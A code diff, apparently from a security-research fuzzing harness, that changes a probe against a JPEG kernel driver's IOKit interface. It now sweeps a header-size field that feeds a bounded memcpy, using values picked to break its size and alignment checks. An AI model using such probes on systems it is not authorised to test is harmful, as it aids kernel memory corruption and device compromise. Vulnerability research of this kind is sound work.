@@ -203,10 +203,14 @@ void ProbeJPEG_Sweep(void) {
     }
     [[ProbeLog shared] log:@"jpeg B: %d selectors accepted a plausible struct", nacc];
 
-    // Phase C: sweep the unvalidated count on the first accepting selector
+    // Phase C: sweep the header-size field.
+    // Static analysis moved the target: in+0x48 is only a trace tag, while
+    // in+0x7c is newHeaderSize fed to a memcpy of up to MARKERRAM_MEM_SIZE
+    // (0x1000) and required to be a multiple of 12. 0, 11 and 0x1001 are the
+    // values that sit on the wrong side of those two checks.
     if (nacc > 0) {
         uint32_t sel = acc_sel[0];
-        const uint32_t vals[] = { 0, 1, 2, 16, 256, 4096, 65536, 0x100000, 0xFFFFFFFFu };
+        const uint32_t vals[] = { 0, 1, 11, 12, 0xFFF, 0x1000, 0x1001, 0x1FF8, 0xFFFFFFFFu };
         for (size_t i = 0; i < sizeof(vals) / sizeof(vals[0]); i++) {
             memset(in, 0, sizeof in);
             *(uint32_t *)(in + 0x00) = 64;
@@ -216,11 +220,11 @@ void ProbeJPEG_Sweep(void) {
             *(uint32_t *)(in + 0x14) = 0x1000;
             *(uint16_t *)(in + 0x18) = 0x1000;
             *(uint32_t *)(in + 0x2C) = 3;
-            *(uint32_t *)(in + 0x48) = vals[i];
+            *(uint32_t *)(in + 0x7C) = vals[i];
             size_t os = sizeof out;
             jpeg_mark("C", sel, vals[i]);
             kern_return_t kr = IOConnectCallStructMethod(conn, sel, in, sizeof in, out, &os);
-            [[ProbeLog shared] log:@"jpeg C: sel %u count=%u kr=0x%08x out=%zu",
+            [[ProbeLog shared] log:@"jpeg C: sel %u newHeaderSize=%u kr=0x%08x out=%zu",
                 sel, vals[i], kr, os];
         }
     }
